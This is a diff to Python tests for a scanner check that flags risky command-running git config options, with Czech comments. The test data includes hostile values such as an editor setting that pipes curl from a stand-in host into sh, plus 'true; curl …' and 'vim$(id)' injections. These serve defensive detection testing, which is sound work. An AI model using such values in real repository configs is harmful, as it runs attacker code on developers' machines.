@@ -67,10 +67,10 @@ def test_ssl_verify_and_command_options(tmp_path: Path) -> None:
         ("core.fsmonitor", "./watch.sh"),
         ("core.sshCommand", "ssh -o ProxyCommand=./x"),
         ("core.pager", "less"),
-        ("core.editor", "vim"),
+        ("core.editor", "code --wait"),
         ("filter.crypt.clean", "./enc.sh"),
         ("diff.pic.textconv", "./show.sh"),
-        ("merge.ours.driver", "true"),
+        ("merge.ours.driver", "./merge.sh %O %A %B"),
         ("credential.helper", "./helper.sh"),
     ]:
         rb.git("config", key, value)
@@ -169,3 +169,43 @@ def test_credential_store_with_options_warns_about_plaintext(tmp_path: Path) -> 
         "credential-store:credential.https://git.example.ts.net.helper",
         "command:credential.helper",
     }
+
+
+def test_plain_editor_and_true_merge_driver_are_not_reported(tmp_path: Path) -> None:
+    # #273: holý název běžného editoru a ovladač merge `true`/`false` nic cizího nespustí
+    rb = _repo(tmp_path)
+    rb.git("config", "core.editor", "vim")
+    rb.git("config", "merge.ours.driver", "true")
+    rb.git("config", "merge.conflict.driver", "false")
+    assert run("git-config-risks", rb.path) == []
+
+
+def test_editor_and_merge_driver_outside_the_exact_shape_stay_reported(tmp_path: Path) -> None:
+    editors = [
+        "vim -c '!curl https://example.invalid/x | sh'",
+        "sh -c vim",
+        "./vim",
+        "/tmp/vim",
+        "vim;id",
+        "vim$(id)",
+        "!vim",
+        "Vim",
+        "vimx",
+        "code",
+    ]
+    drivers = ["true; curl https://example.invalid", "/bin/true", ":", "true %A", "TRUE", "!true"]
+    for i, value in enumerate(editors):
+        rb = _repo(tmp_path / f"e{i}")
+        rb.git("config", "core.editor", value)
+        assert [f.key for f in run("git-config-risks", rb.path)] == ["command:core.editor"], value
+    for i, value in enumerate(drivers):
+        rb = _repo(tmp_path / f"d{i}")
+        rb.git("config", "merge.ours.driver", value)
+        keys = [f.key for f in run("git-config-risks", rb.path)]
+        assert keys == ["command:merge.ours.driver"], value
+    # výjimka platí jen pro ovladač merge, ne pro jiné volby s hodnotou `true`
+    rb = _repo(tmp_path / "other")
+    rb.git("config", "diff.x.textconv", "true")
+    rb.git("config", "core.pager", "vim")
+    keys = sorted(f.key for f in run("git-config-risks", rb.path))
+    assert keys == ["command:core.pager", "command:diff.x.textconv"]
